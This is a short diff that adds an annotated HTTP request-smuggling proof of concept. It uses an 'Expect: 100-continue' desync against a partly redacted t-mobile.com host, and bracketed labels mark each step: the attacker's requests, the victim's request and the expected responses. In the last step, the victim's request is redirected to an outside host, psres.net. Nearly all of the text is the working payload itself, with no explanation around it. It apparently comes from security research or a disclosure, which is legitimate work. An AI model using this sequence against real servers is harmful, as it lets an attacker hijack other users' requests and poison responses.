@@ -1,0 +1,18 @@
+{[!!!attacker!!!]GET /logout HTTP/1.1
+Host: <redacted>.t-mobile.com
+Expect: 100-continue[!!!visible - good implementation!!!]
+Content-Length: 89[!!!visible - good 100 continue handling!!!]
+
+}[!!!100 continue response here!!!][!!!correctly deal with data!!!]{GET /logout HTTP/1.1
+Host: <redacted>.t-mobile.com
+Content-Length: 91
+????: ??????
+
+}[!!!response 1 here!!!]{[!!!attacker!!!]Get / HTTP/1.1
+Host: <redacted>.t-mobile.com
+
+}[!!!response 2 here!!!]{[!!!attacker!!!]GET http://psres.net/assets HTTP/1.1
+X: y[!!!victim!!!]GET / HTTP/1.1
+Host: <redacted>.t-mobile.com
+
+}[!!!redirect response 3 here!!!]{
